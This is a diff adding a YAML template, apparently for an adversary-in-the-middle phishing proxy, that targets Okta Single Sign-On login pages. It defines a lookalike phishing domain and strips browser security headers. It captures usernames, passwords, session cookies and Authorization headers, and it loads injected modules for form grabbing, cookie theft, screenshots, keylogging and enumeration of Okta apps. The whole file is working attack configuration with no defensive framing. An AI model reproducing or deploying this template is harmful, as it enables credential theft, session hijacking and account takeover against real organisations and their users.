@@ -1,0 +1,49 @@
+name: Okta SSO
+description: Okta Single Sign-On login portal credential and session capture
+type: proxy
+version: "1.0"
+
+target:
+  domains:
+    - "{company}.okta.com"
+    - login.okta.com
+
+proxy:
+  phishing_domain: "login-okta.{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - x-frame-options
+    - strict-transport-security
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input[name='identifier']"
+      label: username
+    - selector: "input[name='credentials.passcode']"
+      label: password
+    - selector: "input[name='username']"
+      label: username
+    - selector: "input[name='password']"
+      label: password
+  tokens:
+    - cookie: "sid"
+    - cookie: "DT"
+    - cookie: "JSESSIONID"
+    - cookie: "t"
+    - header: "Authorization"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/form_grabber
+    - creds/cookie_steal
+  delayed_modules:
+    - delay: 60
+      module: spy/screenshot
+    - delay: 300
+      module: creds/keylogger
+  conditional_modules:
+    - condition: "document.querySelector('.app-button, .chiclet-card')"
+      module: cloud/okta_apps
